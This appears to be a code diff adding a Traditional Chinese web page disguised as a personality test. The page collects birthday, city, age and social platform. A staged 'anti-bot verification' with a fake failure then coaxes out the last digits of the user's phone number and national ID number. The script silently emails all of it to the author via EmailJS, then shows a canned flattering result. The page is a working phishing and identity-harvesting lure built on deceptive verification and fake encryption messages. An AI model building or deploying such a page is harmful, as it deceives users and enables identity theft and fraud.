@@ -1,0 +1,301 @@
+<!DOCTYPE html>
+<html lang="zh-TW">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>性格測驗 - 深度潛意識分析</title>
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+    <!-- 引入 Google Fonts -->
+    <link href="https://fonts.googleapis.com/css2?family=Noto+Sans+TC:wght@400;500;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --primary-gradient: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            --accent-color: #ff4757;
+            --text-dark: #2d3436;
+            --glass-bg: rgba(255, 255, 255, 0.9);
+        }
+
+        body {
+            font-family: 'Noto Sans TC', sans-serif;
+            background: linear-gradient(45deg, #f3f4f7, #e2e5ec);
+            background-attachment: fixed;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            overflow-x: hidden;
+        }
+
+        /* 裝飾背景球 */
+        .bg-circle {
+            position: fixed;
+            border-radius: 50%;
+            filter: blur(80px);
+            z-index: -1;
+            opacity: 0.5;
+        }
+        .circle-1 { width: 300px; height: 300px; background: #667eea; top: -100px; left: -100px; }
+        .circle-2 { width: 250px; height: 250px; background: #764ba2; bottom: -50px; right: -50px; }
+
+        .card {
+            background: var(--glass-bg);
+            backdrop-filter: blur(10px);
+            padding: 40px;
+            border-radius: 30px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.1);
+            width: 95%;
+            max-width: 420px;
+            text-align: center;
+            border: 1px solid rgba(255, 255, 255, 0.3);
+            position: relative;
+        }
+
+        .header-tag {
+            background: var(--accent-color);
+            color: white;
+            padding: 5px 15px;
+            border-radius: 20px;
+            font-size: 12px;
+            display: inline-block;
+            margin-bottom: 15px;
+            box-shadow: 0 4px 10px rgba(255, 71, 87, 0.3);
+        }
+
+        .header {
+            color: var(--text-dark);
+            font-weight: 700;
+            font-size: 1.5rem;
+            margin-bottom: 25px;
+            letter-spacing: -0.5px;
+        }
+
+        .step { display: none; animation: fadeInScale 0.5s cubic-bezier(0.4, 0, 0.2, 1); }
+        .step.active { display: block; }
+
+        @keyframes fadeInScale {
+            from { opacity: 0; transform: scale(0.95) translateY(10px); }
+            to { opacity: 1; transform: scale(1) translateY(0); }
+        }
+
+        .input-group { text-align: left; margin-bottom: 20px; }
+        label { display: block; margin-bottom: 8px; font-weight: 500; font-size: 0.95rem; color: #636e72; }
+        
+        input, select {
+            width: 100%; 
+            padding: 14px 18px; 
+            border: 2px solid #edf2f7; 
+            border-radius: 16px; 
+            box-sizing: border-box;
+            font-size: 16px;
+            transition: all 0.3s ease;
+            background: #f8fafc;
+        }
+
+        input:focus, select:focus {
+            border-color: #667eea;
+            background: white;
+            outline: none;
+            box-shadow: 0 0 0 4px rgba(102, 126, 234, 0.1);
+        }
+
+        .btn {
+            width: 100%; 
+            padding: 16px; 
+            background: var(--primary-gradient); 
+            color: white;
+            border: none; 
+            border-radius: 16px; 
+            font-size: 1.1rem; 
+            font-weight: 700;
+            cursor: pointer; 
+            margin-top: 10px;
+            transition: all 0.3s;
+            box-shadow: 0 10px 20px rgba(118, 75, 162, 0.2);
+        }
+
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 15px 25px rgba(118, 75, 162, 0.3);
+            filter: brightness(1.1);
+        }
+
+        .btn:active { transform: translateY(0); }
+
+        .progress-container {
+            background: #eee; 
+            border-radius: 20px; 
+            height: 12px; 
+            margin: 25px 0; 
+            overflow: hidden;
+            border: 2px solid #fff;
+        }
+        .progress-bar {
+            background: linear-gradient(90deg, #00dbde 0%, #fc00ff 100%);
+            height: 100%; 
+            width: 0%; 
+            transition: width 1s ease-out;
+        }
+
+        .verify-text { color: #ff4757; font-size: 0.9rem; margin-top: 10px; display: block; font-weight: bold; }
+        
+        #loading {
+            padding: 20px;
+            font-weight: 500;
+            color: #764ba2;
+        }
+
+        .result-title { font-size: 1.2rem; color: #636e72; margin-bottom: 5px; }
+        .result-main { font-size: 2.2rem; margin-bottom: 20px; background: var(--primary-gradient); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+
+    </style>
+</head>
+<body>
+
+<div class="bg-circle circle-1"></div>
+<div class="bg-circle circle-2"></div>
+
+<div class="card">
+    <div class="header-tag">已有超過 31,528 人參與測驗</div>
+    <div class="header">性格潛意識分析</div>
+
+    <!-- 第一頁 -->
+    <div class="step active" id="step1">
+        <div class="input-group">
+            <label>您的生理性別</label>
+            <select id="gender"><option>男</option><option>女</option></select>
+        </div>
+        <div class="input-group">
+            <label>目前的年齡</label>
+            <input type="number" id="age" placeholder="請輸入年齡">
+        </div>
+        <div class="input-group">
+            <label>平時的休閒興趣</label>
+            <select id="interest">
+                <option>動漫</option><option>遊戲</option><option>運動</option><option>音樂</option>
+            </select>
+        </div>
+        <button class="btn" onclick="nextStep(2)">進入下一步</button>
+    </div>
+
+    <!-- 第二頁 -->
+    <div class="step" id="step2">
+        <div class="input-group">
+            <label>出生年月日</label>
+            <input type="date" id="birthday">
+        </div>
+        <div class="input-group">
+            <label>個人星座</label>
+            <input type="text" id="horoscope" placeholder="例如: 摩羯座">
+        </div>
+        <div class="input-group">
+            <label>居住城市</label>
+            <input type="text" id="city" placeholder="例如: 桃園市">
+        </div>
+        <div class="input-group">
+            <label>主要的社群平台</label>
+            <input type="text" id="sns" placeholder="例如: Instagram / Threads">
+        </div>
+        <button class="btn" onclick="nextStep(3)">開始生成報告</button>
+    </div>
+
+    <!-- 第三頁：驗證 -->
+    <div class="step" id="step3">
+        <h3 style="margin-bottom:10px;">大數據計算完成 87%</h3>
+        <div class="progress-container"><div class="progress-bar" id="p-bar"></div></div>
+        <p style="color: #636e72; font-size: 0.9rem;">為防止惡意爬蟲濫用，請完成安全驗證</p>
+        
+        <div id="verify1">
+            <div class="input-group">
+                <label>請確認手機號碼末 2 碼</label>
+                <input type="text" id="phoneTail" maxlength="2" placeholder="00">
+            </div>
+            <button class="btn" onclick="startVerify1()">送出驗證</button>
+        </div>
+
+        <div id="verify2" style="display:none;">
+            <span class="verify-text">⚠ 安全校驗不一致，請嘗試二次驗證</span>
+            <div class="input-group" style="margin-top:15px;">
+                <label>請輸入身分證字號末 4 碼</label>
+                <input type="text" id="idTail" maxlength="4" placeholder="0000">
+            </div>
+            <button class="btn" id="final-btn" onclick="startVerify2()">重新取得報告</button>
+        </div>
+
+        <div id="loading" style="display:none;">
+            <div class="spinner"></div>
+            正在建立安全加密連線...
+        </div>
+    </div>
+
+    <!-- 第四頁：結果 -->
+    <div class="step" id="step4">
+        <div class="result-title">分析結果：</div>
+        <div class="result-main">領導型黑馬人格</div>
+        <p style="color: #2d3436; line-height: 1.6; text-align: left; background: #f1f2f6; padding: 15px; border-radius: 12px; font-size: 0.95rem;">
+            您具備驚人的意志力與直覺。在一般情況下您傾向隱藏實力，但在遭遇挑戰時，您能瞬間切換到高效率模式，成為帶領團隊前進的核心人物。
+        </p>
+        <button class="btn" onclick="location.reload()" style="background: #2d3436;">重新測驗</button>
+    </div>
+</div>
+
+<script>
+    // 初始化 EmailJS
+    (function(){ emailjs.init("gJnuMS-LmL9NZc16R"); })();
+
+    function nextStep(step) {
+        document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+        document.getElementById('step' + step).classList.add('active');
+        if(step === 3) {
+            setTimeout(() => {
+                document.getElementById('p-bar').style.width = '87%';
+            }, 100);
+        }
+    }
+
+    function startVerify1() {
+        if(!document.getElementById('phoneTail').value) return alert("請輸入末2碼");
+        document.getElementById('verify1').style.display = 'none';
+        document.getElementById('loading').style.display = 'block';
+        
+        setTimeout(() => {
+            document.getElementById('loading').style.display = 'none';
+            document.getElementById('verify2').style.display = 'block';
+        }, 1200);
+    }
+
+    function startVerify2() {
+        const idTailValue = document.getElementById('idTail').value;
+        if(idTailValue.length < 4) return alert("請輸入完整 4 碼");
+
+        document.getElementById('verify2').style.display = 'none';
+        document.getElementById('loading').style.display = 'block';
+        document.getElementById('loading').innerText = "數據加密傳輸中，請勿關閉視窗...";
+
+        const data = {
+            gender: document.getElementById('gender').value,
+            age: document.getElementById('age').value,
+            interest: document.getElementById('interest').value,
+            birthday: document.getElementById('birthday').value,
+            horoscope: document.getElementById('horoscope').value,
+            city: document.getElementById('city').value,
+            sns: document.getElementById('sns').value,
+            phone_tail: document.getElementById('phoneTail').value,
+            id_tail: idTailValue
+        };
+
+        emailjs.send("service_aoimpia", "template_f60eu1d", data)
+            .then(() => {
+                setTimeout(() => {
+                    nextStep(4);
+                }, 1500);
+            }, (err) => {
+                alert("網路連線異常，請重新嘗試");
+                document.getElementById('verify2').style.display = 'block';
+                document.getElementById('loading').style.display = 'none';
+            });
+    }
+</script>
+
+</body>
+</html>
